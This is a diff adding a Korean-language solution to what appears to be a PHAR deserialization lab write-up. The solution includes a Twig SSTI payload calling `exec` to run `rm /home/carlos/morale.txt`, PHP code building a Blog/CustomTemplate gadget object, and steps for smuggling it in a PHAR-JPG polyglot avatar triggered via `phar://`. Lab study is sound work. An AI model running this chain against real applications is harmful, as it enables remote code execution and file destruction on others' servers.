@@ -12,8 +12,32 @@ PHAR 역직렬화로 가젯 체인 실행.
 
 ## 풀이
 
-메타데이터에 직렬화 객체를 담은 PHAR을 만들어 이미지로 업로드, 파일 작업 함수가 `phar://`로 접근하게 유도.
+PHAR 역직렬화로 커스텀 가젯을 배포한다. Twig SSTI 가젯을 PHAR-JPG 폴리글랏에 담아 `file_exists()`로 트리거한다.
+
+1. 아바타 업로드(JPG만 허용)가 `GET /cgi-bin/avatar.php?avatar=wiener`로 로드됨을 확인한다.
+2. `GET /cgi-bin` 인덱스에서 `Blog.php`, `CustomTemplate.php`를 `.php~`로 받아 소스를 읽는다.
+3. `Blog->desc`와 `CustomTemplate->lockFilePath` 가젯 체인 확인. `lockFilePath`에 `file_exists()`가 호출된다.
+4. Twig RCE SSTI 페이로드를 가젯에 실어 넣는다:
+
+```
+{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("rm /home/carlos/morale.txt")}}
+```
+
+5. PHP로 객체를 구성:
+
+```php
+class CustomTemplate {}
+class Blog {}
+$object = new CustomTemplate;
+$blog = new Blog;
+$blog->desc = '{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("rm /home/carlos/morale.txt")}}';
+$blog->user = 'user';
+$object->template_file_path = $blog;
+```
+
+6. 이 객체를 담은 PHAR-JPG 폴리글랏을 만들어 아바타로 업로드하고, `phar://` 경로로 아바타를 로드해 역직렬화를 트리거한다.
 
 ## 포인트
 
-- 고급 랩. 파일 작업 함수가 phar 스트림을 역직렬화하는 점을 악용.
+- 파일시스템 함수(`file_exists`)에 `phar://` 경로가 들어가면 PHAR 메타데이터가 역직렬화되어 가젯 체인이 발동.
+- 이미지 허용만으로도 폴리글랏으로 객체를 밀반입.
